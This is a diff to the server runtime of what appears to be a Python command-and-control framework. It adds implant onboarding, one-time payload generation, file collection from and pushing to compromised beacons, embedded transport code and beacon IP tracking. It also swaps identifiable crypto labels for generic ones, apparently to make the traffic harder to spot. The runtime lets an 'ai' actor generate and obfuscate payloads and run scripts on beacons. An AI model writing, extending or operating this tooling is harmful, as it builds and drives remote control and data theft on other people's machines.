@@ -11,10 +11,13 @@ from typing import Any
 
 from .code_delivery import CodeDeliveryPipeline
 from .file_store import FileStore, new_id, now_iso
+from .file_manager import FileManager
 from .listener_manager import ListenerError, ListenerManager
+from .onboarding import OnboardingManager, OnboardingError
 from .plugin_loader import PluginError, PluginLoader
 from .crypto import open_seal, seal
 from .proxy_manager import ProxyManager
+from .implant_transports import get_transport_source
 from .task_engine import TaskEngine, TaskError
 
 APPROVAL_DECISION_ACTIONS = {
@@ -43,6 +46,12 @@ READ_ONLY_ACTIONS = {
     "approval.pending",
     "server.capabilities",
     "proxy.info",
+    "onboard.rules.list",
+    "onboard.registrations.list",
+    "file.artifact.list",
+    "file.artifact.show",
+    "file.ticket.list",
+    "file.settings.get",
 }
 
 
@@ -59,6 +68,8 @@ class ServerRuntime:
         self.tasks = TaskEngine(self.store, self.pipeline)
         self.listeners = ListenerManager(self)
         self.proxy = ProxyManager(self)
+        self.onboarding = OnboardingManager(self)
+        self.file_manager = FileManager(self)
         self.active_payloads: dict[str, dict] = {}
         self.payload_sources: dict[str, str] = {}
         self._seen_nonces: dict[str, float] = {}
@@ -138,9 +149,11 @@ class ServerRuntime:
         record = self.active_payloads.get(token)
         if not record:
             raise RuntimeErrorBase("unknown or expired payload token")
+        if record.get("_onboarding_instance") and not self.onboarding.is_registered_token(token):
+            raise RuntimeErrorBase("instance token is not registered for online access")
         return record
 
-    def _touch_beacon(self, beacon: dict, payload: dict, protocol: str, heartbeat_data: dict | None = None) -> dict:
+    def _touch_beacon(self, beacon: dict, payload: dict, protocol: str, heartbeat_data: dict | None = None, client_ip: str = "") -> dict:
         beacon_id = payload["beacon_id"]
         rel = f"beacons/{beacon_id}/beacon.json"
         current = self.store.read_json(rel, default={})
@@ -162,6 +175,7 @@ class ServerRuntime:
                 "python_version": beacon.get("python_version", current.get("python_version", "")),
                 "cwd": beacon.get("cwd", current.get("cwd", "")),
                 "protocol": protocol,
+                "remote_ip": client_ip or current.get("remote_ip", ""),
                 "status": "online",
                 "removed": False,
                 "listener_id": payload.get("listener_id"),
@@ -222,7 +236,7 @@ class ServerRuntime:
                 self._persist_active_payload(payload["token"], payload, self.payload_sources.get(payload["id"], ""))
             shared = pow(client_value, int(payload["dh_private"]), prime)
             return hashlib.sha256(
-                str(shared).encode("ascii") + b"pyexec2-dh-v1" + str(payload.get("beacon_id", "")).encode("utf-8")
+                str(shared).encode("ascii") + b"kx-v1" + str(payload.get("beacon_id", "")).encode("utf-8")
             ).digest()
         # Backward compatibility for payloads generated before DH support.
         return base64.b64decode(payload["key_b64"])
@@ -248,13 +262,25 @@ class ServerRuntime:
                 self._poll_cache.pop(oldest, None)
 
     def transport_poll(self, request: dict) -> dict:
+        kind = str(request.get("kind", ""))
+        client_ip = str(request.get("_client_ip", ""))
+        if kind == "onboard_register":
+            return self.onboarding.register(request, client_ip=client_ip)
+        if kind == "onboard_verify":
+            return self.onboarding.verify(request, client_ip=client_ip)
+        if kind == "onboard_online":
+            return self.onboarding.online(request, client_ip=client_ip)
         token = request.get("payload_token", "")
         payload = self._payload_for_token(token)
         key = self._payload_key(payload, str(request.get("client_pub", "")))
         sealed = base64.b64decode(request["data"])
-        raw = open_seal(key, sealed, b"pyexec2-implant")
+        raw = open_seal(key, sealed, b"channel-in")
         inner = json.loads(raw.decode("utf-8"))
         request_id = str(inner.get("request_id") or "")
+        if inner.get("kind") == "fork_provision":
+            result = self.onboarding.provision_fork(payload)
+            sealed_result = seal(key, json.dumps(result, ensure_ascii=False).encode("utf-8"), b"channel-out")
+            return {"data": base64.b64encode(sealed_result).decode("ascii")}
         cache_key = (str(payload.get("token", token)), request_id) if request_id else None
         if payload.get("replay_protection"):
             now = time.time()
@@ -267,7 +293,7 @@ class ServerRuntime:
                 if nonce in self._seen_nonces:
                     raise RuntimeErrorBase("poll replay detected")
                 self._seen_nonces[nonce] = now
-        beacon = self._touch_beacon(inner.get("beacon", {}), payload, inner.get("protocol", payload.get("protocol", "")), inner.get("heartbeat"))
+        beacon = self._touch_beacon(inner.get("beacon", {}), payload, inner.get("protocol", payload.get("protocol", "")), inner.get("heartbeat"), client_ip=str(request.get("_client_ip", "")))
         if cache_key:
             cached = self._poll_cache_get(cache_key)
             if cached is not None:
@@ -320,7 +346,7 @@ class ServerRuntime:
             response["interval_hint"] = 2
         if upgrade_requests:
             response["upgrade_apply"] = True
-        sealed_response = seal(key, json.dumps(response, ensure_ascii=False).encode("utf-8"), b"pyexec2-server")
+        sealed_response = seal(key, json.dumps(response, ensure_ascii=False).encode("utf-8"), b"channel-out")
         response_outer = {"data": base64.b64encode(sealed_response).decode("ascii")}
         if cache_key:
             self._poll_cache_put(cache_key, response_outer)
@@ -436,8 +462,9 @@ class ServerRuntime:
     # ------------------------------------------------------------------
     # Client actions
     # ------------------------------------------------------------------
-    async def handle_action(self, action: str, args: dict | None = None, actor: str = "human", origin: str = "web") -> dict:
+    async def handle_action(self, action: str, args: dict | None = None, actor: str = "human", origin: str = "web", note: str = "") -> dict:
         args = args or {}
+        note = str(note or "").strip()
         if actor not in {"human", "ai", "ai_approval"}:
             return {"status": "error", "error": "unknown actor role"}
         if action in APPROVAL_DECISION_ACTIONS and actor not in {"human", "ai_approval"}:
@@ -445,7 +472,7 @@ class ServerRuntime:
         # Humans always bypass approval policy. AI worker and AI approver
         # actions remain governed by all-allow vs per-action approval.
         if actor in {"ai", "ai_approval"} and self.approval_mode == "per_action" and action not in READ_ONLY_ACTIONS and not action.startswith("approval."):
-            approval = self._create_approval(action, args, actor)
+            approval = self._create_approval(action, args, actor, note=note)
             return {"status": "approval_required", "approval": approval}
         try:
             result = await self._dispatch(action, args, actor=actor)
@@ -475,9 +502,9 @@ class ServerRuntime:
                 "listener.delete", "listener.protocols", "listener.remove", "listener.restart", "listener.show", "listener.start", "listener.stop",
                 "auto.global.get", "auto.global.set", "beacon.auto.run", "beacon.auto.set", "beacon.clear", "beacon.note", "beacon.settings", "beacon.stash",
                 "group.batch_dispatch", "group.create", "group.delete", "group.list", "group.update",
-                "payload.generate", "plugin.create", "plugin.delete", "plugin.list", "plugin.reload",
+                "payload.generate", "payload.generate_registration", "payload.generate_onetime", "plugin.create", "plugin.delete", "plugin.list", "plugin.reload",
                 "plugin.save", "plugin.show", "protocol.upgrade", "proxy.info", "proxy.start", "proxy.stop",
-                "file.upload_chunk", "payload.obfuscate", "result.get", "script.run", "server.capabilities", "server.config.get", "server.config.set",
+                "file.artifact.delete", "file.artifact.list", "file.artifact.show", "file.collect", "file.push", "file.settings.get", "file.settings.set", "file.ticket.create", "file.ticket.delete", "file.ticket.delete_invalid", "file.ticket.list", "file.ticket.update", "file.upload_chunk", "onboard.rules.add", "onboard.rules.delete", "onboard.rules.list", "onboard.rules.update", "onboard.registrations.list", "payload.obfuscate", "result.get", "script.run", "server.capabilities", "server.config.get", "server.config.set",
                 "server.report", "server.status", "task.cancel", "task.create", "task.list", "task.show",
             ])
             return {
@@ -542,8 +569,46 @@ class ServerRuntime:
             return self._set_beacon_auto(args)
         if action == "beacon.auto.run":
             return self._run_beacon_auto(args)
+        if action == "file.artifact.list":
+            return self.file_manager.list_artifacts()
+        if action == "file.artifact.show":
+            return self.file_manager.show_artifact(str(args.get("artifact_id", "")))
+        if action == "file.artifact.delete":
+            return self.file_manager.delete_artifact(str(args.get("artifact_id", "")))
+        if action == "file.ticket.list":
+            return self.file_manager.list_tickets()
+        if action == "file.ticket.create":
+            return self.file_manager.create_ticket(args)
+        if action == "file.ticket.update":
+            return self.file_manager.update_ticket(str(args.get("ticket_id", "")), args)
+        if action == "file.ticket.delete":
+            return self.file_manager.delete_ticket(str(args.get("ticket_id", "")))
+        if action == "file.ticket.delete_invalid":
+            return self.file_manager.delete_invalid_tickets()
+        if action == "file.settings.get":
+            return self.file_manager.settings()
+        if action == "file.settings.set":
+            return self.file_manager.set_settings(args)
+        if action == "file.collect":
+            return self.file_manager.collect(args)
+        if action == "file.push":
+            return self.file_manager.push(args)
         if action == "payload.generate":
             return self.runtime_payload_generate(args)
+        if action == "payload.generate_registration":
+            return self.onboarding.generate_registration_payload(args)
+        if action == "payload.generate_onetime":
+            return self.onboarding.generate_one_time_payload(args)
+        if action == "onboard.rules.list":
+            return self.onboarding.list_rules()
+        if action == "onboard.rules.add":
+            return self.onboarding.add_rule(args)
+        if action == "onboard.rules.update":
+            return self.onboarding.update_rule(str(args.get("rule_id", "")), args)
+        if action == "onboard.rules.delete":
+            return self.onboarding.delete_rule(str(args.get("rule_id", "")))
+        if action == "onboard.registrations.list":
+            return self.onboarding.list_registrations()
         if action == "payload.obfuscate":
             return self.runtime_payload_obfuscate(args)
         if action == "beacon.list":
@@ -624,7 +689,15 @@ class ServerRuntime:
         if action == "proxy.info":
             return self.proxy.info()
         if action == "proxy.start":
-            await self.proxy.start()
+            username = str(args.get("username") or "").strip()
+            password = str(args.get("password") or "")
+            if not username or not password:
+                raise RuntimeErrorBase("proxy username and password are required")
+            await self.proxy.start(
+                port=args.get("port"),
+                username=username,
+                password=password,
+            )
             data = self.proxy.info()
             data["status"] = "started"
             return data
@@ -639,7 +712,12 @@ class ServerRuntime:
             target = str(args.get("protocol", ""))
             if target not in {"tcp", "udp", "http", "https", "dns"}:
                 raise RuntimeErrorBase("unsupported protocol")
-            payload = {"protocol": target, "host": args.get("host", ""), "port": args.get("port")}
+            payload = {
+                "protocol": target,
+                "host": args.get("host", ""),
+                "port": args.get("port"),
+                "transport_code": get_transport_source(target),
+            }
             for key in ("url", "token", "key"):
                 if args.get(key):
                     payload[key] = args[key]
@@ -994,12 +1072,13 @@ class ServerRuntime:
                 created.append(task)
         return {"group_id": group_id, "created": created, "skipped": skipped}
 
-    def _create_approval(self, action: str, args: dict, actor: str = "ai") -> dict:
+    def _create_approval(self, action: str, args: dict, actor: str = "ai", note: str = "") -> dict:
         approval_id = new_id("appr_")
         record = {
             "id": approval_id,
             "action": action,
             "args": args,
+            "note": str(note or "未提供备注"),
             "actor": actor,
             "status": "pending",
             "created_at": now_iso(),
